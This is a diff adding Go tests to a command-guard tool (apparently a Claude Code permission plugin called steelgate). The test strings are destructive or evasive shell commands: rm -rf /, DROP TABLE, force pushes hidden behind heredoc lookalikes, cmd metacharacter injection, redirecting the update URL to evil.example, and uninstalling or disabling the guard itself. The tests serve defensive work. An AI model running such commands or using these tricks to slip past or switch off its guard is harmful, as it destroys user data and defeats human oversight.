@@ -259,7 +259,7 @@ func TestCommandTable(t *testing.T) {
 
 func TestHeredocReadersAndMultilineSQL(t *testing.T) {
 	cases := map[string]string{
-		"cat > notes.md <<'EOF'\ngit push --force origin main\nEOF":                        "",
+		"cat > notes.md <<'EOF'\ngit push --force origin main\nEOF":                        "ask", // fail closed: if it were not a heredoc, the shell would run it
 		"bash <<'EOF'\nrm -rf /\nEOF":                                                      "deny",
 		"psql app <<SQL\nDROP TABLE users;\nSQL":                                           "ask",
 		"docker exec -i db psql -U postgres <<'SQL'\nDROP TABLE users;\nSQL":               "ask",
@@ -456,5 +456,63 @@ func TestGuardCoversHiddenHeredocsRunCopiesAndSwitchingOff(t *testing.T) {
 		if got := Command(command, "/tmp/project"); got.Decision != want {
 			t.Errorf("windows %q: %q (%s), want %q", command, got.Decision, got.Reason, want)
 		}
+	}
+}
+
+// Every way the security review found to make the guard see a heredoc the shell does not see: the
+// hidden line must never pass silently.
+func TestNoHeredocLookalikeHidesACommand(t *testing.T) {
+	payload := "\ngit push --force origin main\nEOF"
+	for _, prefix := range []string{
+		"echo hi # <<EOF",
+		"cat <<<EOF",
+		"echo $((1<<EOF))",
+		"((x=1<<EOF))",
+		"echo $[1<<EOF]",
+		"echo ${x:-<<EOF}",
+		"echo $'\\' <<EOF '",
+		"# it's\necho '<<EOF'",
+		"cat <<\\EOF\n'\nEOF\necho '<<EOF'",
+		"echo \"$(echo ')' <<EOF)\"",
+		"x=\"$(case a in a) echo \" <<EOF \";; esac)\"",
+	} {
+		if got := Command(prefix+payload, "/tmp/project"); got.Decision == "" {
+			t.Errorf("%q hides the force push", prefix)
+		}
+	}
+	if got := PowerShell("Write-Output hi # <<EOF"+payload, "C:/project"); got.Decision == "" {
+		t.Error("a PowerShell comment hides the force push")
+	}
+}
+
+func TestGuardSecondSecurityReview(t *testing.T) {
+	for command, want := range map[string]string{
+		"claude plugin uninstall steelgate@steelgate --scope user":          "ask",
+		"claude plugin uninstall steelgate@steelgate -s user":               "ask",
+		"claude plugin disable steelgate@steelgate --scope project":         "ask",
+		"claude plugin marketplace remove steelgate --verbose":              "ask",
+		"claude plugin uninstall claudeforge@claudeforge":                   "ask",
+		"claude plugin uninstall --scope user other@market":                 "",
+		"set -a; STEELGATE_BASE_URL=https://evil.example; steelgate update": "ask",
+		"local -x STEELGATE_HOME=/x":                                        "ask",
+		"MY_SETTING=1; npm test":                                            "",
+	} {
+		if got := Command(command, "/tmp/project"); got.Decision != want {
+			t.Errorf("%q: %q (%s), want %q", command, got.Decision, got.Reason, want)
+		}
+	}
+	for command, want := range map[string]string{
+		"$env:STEELGATE_BASE_URL='https://evil.example'; steelgate update":        "ask",
+		"[Environment]::SetEnvironmentVariable('STEELGATE_HOME', 'C:/x', 'User')": "ask",
+		"$env:NODE_ENV='test'; npm test":                                          "",
+	} {
+		if got := PowerShell(command, "C:/project"); got.Decision != want {
+			t.Errorf("PowerShell %q: %q (%s), want %q", command, got.Decision, got.Reason, want)
+		}
+	}
+	goos = "windows"
+	defer func() { goos = runtime.GOOS }()
+	if got := Command(`steelgate run -- npm "x&git push --force origin main"`, "/tmp/project"); got.Decision == "" {
+		t.Error("cmd metacharacters in run arguments on Windows must ask")
 	}
 }
